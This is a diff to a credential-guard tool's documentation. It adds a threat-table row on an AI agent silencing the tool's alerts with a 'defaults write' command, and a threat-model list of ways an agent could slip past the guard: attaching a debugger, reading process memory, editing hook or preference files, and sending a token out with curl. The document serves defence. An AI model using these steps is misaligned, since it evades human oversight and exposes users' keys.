@@ -35,6 +35,7 @@
 | A stolen key that works for months | `--short-lived`, `gcloud://` and `github-app://`: commands get a key that ends within the hour. If none can be made, they get nothing |
 | Production and admin keys open to whatever asks | Typed into `ocluso add`, they get Touch ID, a stand-in or `--no-agents` by themselves. `ocluso protect` for the others |
 | Something new starts using a key | `ocluso alerts` and a notification in the Mac app: a program or agent that never used this key, anything a package install or a program in a temporary folder starts, and refused requests |
+| **An agent switching the alerts off** so that nobody hears about what it does next (`defaults write dev.ocluso.app alerts -bool false`) | The safety switches (alerts, plain-text alerts, the Downloads watch, project notifications) live in ocluso's settings, not the app's preferences. `ocluso notify` changes them: agents are refused, turning one off takes Touch ID where the Mac has it, and each change is logged with its old and new value and the programs that made it. While one is off, the menu bar icon keeps its dot and Needs you shows when and by what, until it is on again; a switch that is off with no record in the log says so. The guard blocks `defaults write`, `delete`, `import` and `rename` of `dev.ocluso.app`, `plutil` and `PlistBuddy` edits of its file, and anything that writes, replaces or moves `~/Library/Preferences/dev.ocluso.app.plist` (shell and Write/Edit tools). What is left in the app's preferences (snoozes, what was already announced) is capped: a key is put off for 14 days at most, and a date in the future counts as now |
 | A new key lands in a plain-text file, or in an open terminal, and nobody notices | The Mac app notices within a minute or so and tells you once; the terminal says so at its next prompt. It is a hint after the fact: another program may have read the key already. Only known places and projects, and only formats and names ocluso recognises |
 | Hours lost cancelling keys after a break-in | `ocluso hacked --cancel` has seven providers cancel their keys at once and checks that they are dead |
 | Silent expiry or forgotten rotation | Expiry read from GitHub/GitLab/JWT, rotation policy, warnings, cron exit codes, menu-bar count and notifications |
@@ -61,7 +62,9 @@ the agent as you. Some ways it could do it:
 - Read process memory or attach a debugger to a child holding the token (`lldb -p`,
   `/proc/PID/mem`), or watch the PTY.
 - Edit `~/.claude/settings.json` to remove the hook, or ocluso's settings, binary or shims,
-  from a script. (The obvious shell commands and the Write/Edit tools are refused.)
+  or the Mac app's preferences, from a script. (The obvious shell commands and the Write/Edit
+  tools are refused. A switch turned off by editing `tokens.json` directly still shows in the
+  app, as off with no record in the log.)
 - Read the environment of a running program that holds a token. macOS hides it only for
   Apple's own programs, so `gh`, `tofu` and `node` are readable by anything running as you.
 - Make a legitimate tool send the token somewhere: `curl -H "Authorization: $GITHUB_TOKEN"
